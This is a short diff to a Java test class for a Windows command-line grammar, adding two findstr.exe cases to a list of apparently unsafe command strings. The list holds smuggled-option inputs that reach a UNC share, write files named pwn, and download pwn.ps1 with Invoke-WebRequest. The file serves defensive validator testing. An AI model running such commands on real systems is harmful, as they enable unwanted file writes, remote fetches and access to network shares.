@@ -760,6 +760,8 @@ class WindowsCommandLineGrammarTest {
             "sort.exe -rk -- -o C:\\temp\\pwn.txt C:\\temp\\in.txt",
             "sort.exe --key /o C:\\temp\\pwn.txt C:\\temp\\in.txt",
             "sed.exe -n 'p' -l",
+            "findstr.exe -k:v=\\\\server\\share",
+            "findstr.exe -k=v:\\\\server\\share",
             "Microsoft.PowerShell.Management\\Get-Service -Name '--' -ComputerName localhost",
             "Microsoft.PowerShell.Utility\\Invoke-WebRequest -UserAgent '--' -OutFile C:\\temp\\pwn.ps1 -Uri https://example.com",
             "Microsoft.PowerShell.Utility\\Invoke-WebRequest '--' -Credential admin https://example.com"
